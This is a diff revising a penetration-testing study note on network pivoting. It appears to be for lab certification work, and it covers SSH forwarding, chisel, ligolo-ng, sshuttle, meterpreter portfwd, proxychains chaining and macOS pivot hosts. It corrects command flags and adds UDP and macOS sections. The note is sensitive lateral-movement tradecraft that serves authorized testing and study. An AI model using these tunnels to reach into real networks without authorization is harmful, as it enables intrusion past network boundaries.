@@ -1,6 +1,6 @@
 # Pivoting, Tunneling & Port Forwarding
 
-#Pivoting #Tunnel #Tunneling #PortForwarding #SOCKS #Chisel #Ligolo #proxychains #sshuttle #dnscat2 #reGeorg #DNSTunneling #ICMPTunneling #LateralMovement
+#Pivoting #Tunnel #Tunneling #PortForwarding #SOCKS #Chisel #Ligolo #proxychains #sshuttle #dnscat2 #reGeorg #DNSTunneling #ICMPTunneling #LateralMovement #macOS
 
 ## What is this?
 
@@ -130,7 +130,9 @@ netstat -antp | grep 1234
 
 > [!warning] **Forwarding a loopback-only web UI? Firefox will bypass your proxy for `localhost`.** When you pull an internal service to `127.0.0.1:<port>` with `-L` and try to view it through Burp, Firefox sends localhost traffic **direct**, so Burp sees nothing and the requests never get logged/intercepted. Fix: `about:config` → set **`network.proxy.allow_hijacking_localhost = true`** (or forward to a `/etc/hosts` alias instead of `127.0.0.1`). Same trap bites any "proxy the tunneled loopback app" workflow.
 
-Creates a SOCKS proxy on your local machine — route all proxychains traffic through it.
+### Dynamic port forwarding (-D) — SOCKS proxy
+
+Creates a SOCKS proxy on your local machine — route all proxychains traffic through it. One listener reaches *any* host/port the pivot can reach, instead of one tunnel per service.
 
 ```bash
 ssh -D 9050 user@10.129.202.64
@@ -150,7 +152,12 @@ Pivot host connects out to attacker and creates a reverse tunnel. Useful when yo
 ```bash
 # Run on ATTACKER — tells pivot host to forward its port 9090 → attacker's port 9050
 ssh -R <pivotIP>:9090:0.0.0.0:9050 ubuntu@<pivotIP> -vN
+
+# Safe default — bind the pivot's LOOPBACK (always allowed), then use it from on-box
+ssh -R 9090:0.0.0.0:9050 ubuntu@<pivotIP> -vN
 ```
+
+> [!warning] **A bind address on `-R` is ignored unless the pivot's sshd allows it.** `man 5 sshd_config`: *"By default, sshd binds remote port forwardings to the loopback address"* and **`GatewayPorts` defaults to `no`**. So `-R <pivotIP>:9090:...` quietly gives you `127.0.0.1:9090` **on the pivot** — other internal hosts can't reach it, and you get no error. To expose it network-wide the pivot needs `GatewayPorts yes` (bind wildcard) or `clientspecified` (honour your address) in `/etc/ssh/sshd_config` + an sshd reload — a config change on a target, so prefer the loopback form, or relay it onward with socat/netsh instead.
 
 ### SSH ProxyJump (-J)
 
@@ -220,12 +227,16 @@ Fast TCP/UDP tunneling over HTTP, encrypted with SSH. One binary, works on Linux
 ### Get binary
 
 ```bash
-# Pre-built releases (recommended over building from source)
-wget https://github.com/jpillora/chisel/releases/latest/download/chisel_linux_amd64.gz
-gunzip chisel_linux_amd64.gz
-mv chisel_linux_amd64 chisel
-chmod +x chisel
+# Release assets are VERSION-STAMPED (chisel_1.12.0_linux_amd64.gz), so a static
+# /releases/latest/download/chisel_linux_amd64.gz URL 404s. Resolve it from the API:
+curl -s https://api.github.com/repos/jpillora/chisel/releases/latest \
+  | grep -o 'https://[^"]*linux_amd64\.gz' | head -1 | xargs -r curl -sLO
+gunzip chisel_*_linux_amd64.gz && mv chisel_*_linux_amd64 chisel && chmod +x chisel
 
+# Kali also packages it — check before downloading anything
+which chisel || sudo apt install chisel
+
+# Windows / macOS pivots: swap the grep for windows_amd64.gz or darwin_arm64.gz
 # Transfer to pivot host
 scp chisel user@10.129.202.64:~/
 ```
@@ -244,13 +255,15 @@ scp chisel user@10.129.202.64:~/
 ### Reverse SOCKS (attacker hosts the server — preferred when pivot can't receive inbound)
 
 ```bash
-# Attacker — run reverse server
-sudo ./chisel server --reverse -v -p 1234 --socks5
+# Attacker — run reverse server (--reverse is all R: remotes need)
+sudo ./chisel server --reverse -v -p 1234
 
 # Pivot host — connect back to attacker
 ./chisel client -v 10.10.14.17:1234 R:socks
 # Proxy on attacker at 127.0.0.1:1080
 ```
+
+> [!note] **`--socks5` is for *forward* SOCKS only** — it enables the *server's* own SOCKS endpoint, which a client reaches with a plain `socks` remote. For `R:socks` the exit node is the **client**, so `--reverse` alone is enough (tested both ways on chisel 1.12.1: identical result). Harmless to pass, but it misleads you about which side proxies.
 
 ### Port forwarding with chisel
 
@@ -260,7 +273,26 @@ sudo ./chisel server --reverse -v -p 1234 --socks5
 
 # Reverse forward — internal target port accessible on attacker
 ./chisel client 10.10.14.17:1234 R:8080:172.16.5.19:80
+
+# Expose the PIVOT'S OWN loopback service (remote-host defaults to the
+# server's 127.0.0.1) — the stable-SSH trick below in one remote
+./chisel client 10.10.14.17:1234 R:2222:127.0.0.1:22
 ```
+
+### Chisel carries UDP too
+
+The remote spec takes a trailing `/<protocol>` (defaults to `tcp`), so chisel tunnels UDP without a separate socat relay — useful for internal DNS, SNMP, and Kerberos/NTP:
+
+```bash
+# Attacker's 15353/udp → internal DNS server 172.16.5.10:53
+./chisel client 10.129.202.64:1234 15353:172.16.5.10:53/udp
+dig -p 15353 @127.0.0.1 inlanefreight.local
+
+# Reverse direction works the same
+./chisel client 10.10.14.17:1234 R:1161:172.16.5.20:161/udp
+```
+
+> [!warning] **UDP *through SOCKS* is a different feature and isn't in the shipped build.** Upstream master added `udpsocks` / `R:udpsocks` (SOCKS5 UDP ASSOCIATE), but Kali's **1.12.1** help lists only the `/udp` remote form above — so proxychains still can't carry UDP here. Check your build with `chisel client --help` before planning around it; otherwise relay UDP with [[#UDP Pivoting via Socat|socat]].
 
 ---
 
@@ -350,14 +382,17 @@ sudo ip link set ligolo up
 ### Get binaries
 
 ```bash
-# Download from releases
-wget https://github.com/nicocha30/ligolo-ng/releases/latest/download/proxy_linux_amd64.tar.gz
-wget https://github.com/nicocha30/ligolo-ng/releases/latest/download/agent_linux_amd64.tar.gz
-tar -xzf proxy_linux_amd64.tar.gz
-tar -xzf agent_linux_amd64.tar.gz
+# Assets are version-stamped (ligolo-ng_agent_0.9.2_linux_amd64.tar.gz), so the old
+# /releases/latest/download/agent_linux_amd64.tar.gz URL 404s. Resolve from the API:
+API=https://api.github.com/repos/nicocha30/ligolo-ng/releases/latest
+curl -s $API | grep -o 'https://[^"]*proxy_[0-9.]*_linux_amd64\.tar\.gz' | head -1 | xargs -r curl -sLO
+curl -s $API | grep -o 'https://[^"]*agent_[0-9.]*_linux_amd64\.tar\.gz' | head -1 | xargs -r curl -sLO
+tar -xzf ligolo-ng_proxy_*_linux_amd64.tar.gz
+tar -xzf ligolo-ng_agent_*_linux_amd64.tar.gz
 
-# Windows agent (for Windows pivot)
-wget https://github.com/nicocha30/ligolo-ng/releases/latest/download/agent_windows_amd64.zip
+# Other pivot OSes — swap the pattern (agent builds: windows, darwin, freebsd, openbsd;
+# each amd64/arm64, so an Apple-Silicon or ARM pivot is covered too)
+curl -s $API | grep -o 'https://[^"]*agent_[0-9.]*_windows_amd64\.zip' | head -1 | xargs -r curl -sLO
 ```
 
 ### Start proxy on attacker
@@ -381,8 +416,10 @@ sudo ./proxy -selfcert -laddr 0.0.0.0:11601
 ```bash
 ligolo-ng » session                     # list sessions
 ligolo-ng » session                     # select session (enter number)
-[Agent] » start                         # start the tunnel
+[Agent] » start                         # start the tunnel (alias of tunnel_start)
 ```
+
+> [!tip] **`autoroute` does interface + routes + tunnel in one step.** After selecting the session, `autoroute` reads the agent's own interface list, prompts you to multi-select which of its subnets to route, then creates the interface, adds those routes, and starts the tunnel — the fastest path when you just want "route whatever this pivot can see." The step-by-step commands below are the manual equivalent when you want control over naming/subnets.
 
 ### Add route to internal subnet (attacker)
 
@@ -416,18 +453,20 @@ curl http://240.0.0.1:8080/
 When the pivot can't dial out to you (strict egress) but you *can* reach the pivot, flip the direction — the agent listens and the proxy connects to it:
 
 ```bash
-# On the pivot — agent binds and waits
-./agent -bind -laddr 0.0.0.0:11601 -selfcert
+# On the pivot — agent binds and waits.  -bind TAKES THE ADDRESS itself:
+./agent -bind 0.0.0.0:11601
 
 # In the proxy console — connect out to the agent
 ligolo-ng » connect_agent --ip <pivot_ip>:11601 --ignore-cert
 ```
 
+> [!warning] **`-laddr` and `-selfcert` are *proxy* flags, not agent flags.** The agent's bind option is a single string flag — `-bind ip:port` — so `-bind -laddr …` makes Go read `-laddr` as `-bind`'s value and the listener never comes up right. Verified against `cmd/agent/main.go`: the agent's flags are `-connect`, `-bind`, `-ignore-cert`, `-accept-fingerprint`, `-proxy` (route the connect-back through an HTTP/SOCKS proxy the pivot already has), `-ua`, `-retry`/`-retry-delay`, `-reconnect`/`-reconnect-delay`/`-reconnect-timeout`, `-v`, `-version`. The TLS/cert and `-laddr` listen-address flags live on the *proxy* side.
+
 ### Double pivot with ligolo-ng (pivot → internal host → deeper subnet)
 
 Add a listener on the pivot host that forwards to a third host:
 
-```json
+```text
 [Agent] » listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601
 ```
 
@@ -481,6 +520,15 @@ portfwd add -l 3300 -p 3389 -r 172.16.5.19
 # Reverse forward: internal host port 1234 → attacker 8081
 portfwd add -R -l 8081 -p 1234 -L 10.10.14.18
 ```
+
+> [!note] **The flags change meaning when `-R` is set** (from meterpreter's `portfwd` source). Easy to reverse by accident:
+>
+> | Flag | Forward (default) | Reverse (`-R`) |
+> |---|---|---|
+> | `-l` | local port to **listen** on (your box) | local port to **connect** to |
+> | `-p` | remote port to **connect** to | remote port to **listen** on |
+> | `-r` | remote host to connect to | — |
+> | `-L` | local host to listen on (optional) | local host to connect to |
 
 ### Multi/handler for reverse shell through pivot
 
@@ -550,9 +598,20 @@ sudo sshuttle -r ubuntu@10.129.202.64 172.16.5.0/23 -v
 
 # Multiple subnets
 sudo sshuttle -r ubuntu@10.129.202.64 172.16.5.0/23 10.10.10.0/24 -v
+
+# Let sshuttle discover the pivot's own subnets, and forward DNS through the tunnel
+sudo sshuttle -r ubuntu@10.129.202.64 -N --dns -v
 ```
 
-> Direct scans work without proxychains — sshuttle handles routing transparently.
+| Flag | Use |
+|---|---|
+| `-N` / `--auto-nets` | ask the pivot for its routes instead of naming subnets by hand |
+| `--dns` | capture local DNS and resolve it on the pivot — needed to reach AD hosts by name |
+| `-H` / `--auto-hosts` | scan for internal hostnames and add them to your `/etc/hosts` |
+| `-x <subnet>` | exclude a subnet (e.g. keep your SSH route out of the tunnel) |
+| `--python <path>` | point at the pivot's python if the default isn't found |
+
+> Direct scans work without proxychains — sshuttle handles routing transparently. It needs **root on the attacker** (it installs firewall rules) and **python on the pivot**; it does **not** carry inbound/bind connections or non-IP protocols.
 
 ---
 
@@ -622,6 +681,27 @@ Uses RDP Dynamic Virtual Channels to tunnel SOCKS through an existing RDP sessio
 
 6. Configure Proxifier on pivot host → 127.0.0.1:1080
 ```
+
+---
+
+## macOS Pivoting Tools
+
+A compromised Mac is a Unix pivot — most of this note works unchanged, with a few swaps:
+
+| Need | macOS answer |
+|---|---|
+| SSH `-L`/`-R`/`-D`, ProxyJump | **native** — macOS ships OpenSSH; identical syntax to Linux |
+| ligolo-ng agent | `darwin_amd64` **and** `darwin_arm64` (Apple Silicon) builds in releases — same console workflow |
+| chisel | `darwin_amd64` / `darwin_arm64` builds; or `brew install chisel` |
+| sshuttle (transparent) | works, but auto-selects the **`pf`** method (BSD packet filter), not Linux `nat`/iptables — needs root for `pfctl` |
+| Windows `netsh portproxy` | no equivalent; use `pf` rdr rules or just socat |
+
+```bash
+# socat is the most portable relay on a Mac (brew install socat, or often already present)
+socat TCP4-LISTEN:8080,fork TCP4:172.16.5.19:8443
+```
+
+> [!note] Internal routing from the Mac itself (`route add -net ...`) uses BSD `route` syntax, not iproute2 `ip route`. For scanning *through* the Mac, ligolo-ng's TUN interface runs on **your** attack box regardless of the pivot's OS — so the pivot being macOS changes only which `agent` binary you drop.
 
 ---
 
@@ -770,12 +850,12 @@ When you have two independent SOCKS proxies pointing at different pivot hops, ch
 
 ```bash
 # /etc/proxychains4.conf — chain two pivots
-# Proxy 1: chisel SOCKS on pivot1 at port 1080
-# Proxy 2: SSH -D SOCKS on pivot2 at port 9050 (reachable via pivot1)
+# Hop 1: a SOCKS listener on YOUR box (chisel reverse / ssh -D to pivot1)
+# Hop 2: a SOCKS listener running ON pivot2, addressed by its INTERNAL IP
 
 [ProxyList]
-socks5  127.0.0.1 1080    # hop 1 — pivot1 (chisel/SSH to 10.129.x.x)
-socks5  127.0.0.1 9050    # hop 2 — pivot2's SOCKS (reachable through hop 1)
+socks5  127.0.0.1   1080    # hop 1 — local listener into pivot1
+socks5  172.16.5.19 1080    # hop 2 — pivot2's own SOCKS, dialled BY pivot1
 ```
 
 ```bash
@@ -787,7 +867,9 @@ proxychains4 crackmapexec smb 172.16.6.0/24
 proxychains4 xfreerdp /v:172.16.6.25 /u:admin /p:pass@123
 ```
 
-> [!tip] Use `strict_chain` mode (default in proxychains4) to ensure all proxies are used in order and fail loudly if one is unreachable. Use `dynamic_chain` if one proxy may be offline.
+> [!warning] **Only hop 1 is addressed from your box.** Every later entry is dialled *by the proxy before it*, so hop 2's address must be reachable **from pivot1** — normally pivot2's internal IP (`172.16.5.19`), never a second `127.0.0.1`. Writing `127.0.0.1` twice tells pivot1 to connect to *its own* loopback, which only works if the second proxy happens to run on pivot1 itself. Get pivot2's SOCKS listening on an interface pivot1 can reach (`ssh -D 0.0.0.0:1080` there, or chisel), then address it by that IP.
+
+> [!tip] `strict_chain` is the active default in Kali's `/etc/proxychains4.conf` (verified) — all proxies are used in order and the chain fails loudly if one is unreachable. Switch to `dynamic_chain` if a proxy may be offline. `proxy_dns` is also on by default, so DNS resolves through the chain.
 
 ---
 
@@ -819,6 +901,7 @@ Beyond the CPTS toolkit above, these come up constantly in real engagements — 
 | Firewall blocks all but ICMP | ptunnel-ng |
 | Transparent routing without proxychains | sshuttle |
 | Pivoting already in Metasploit session | autoroute + socks_proxy |
+| macOS pivot box | native `ssh`, ligolo/chisel `darwin` builds, sshuttle (`pf`) |
 
 ---
 
@@ -865,5 +948,5 @@ WINDOWS PIVOT
 ---
 
 *Created: 2026-02-27*
-*Updated: 2026-09-01*
+*Updated: 2026-10-14*
 *Model: claude-opus-5*
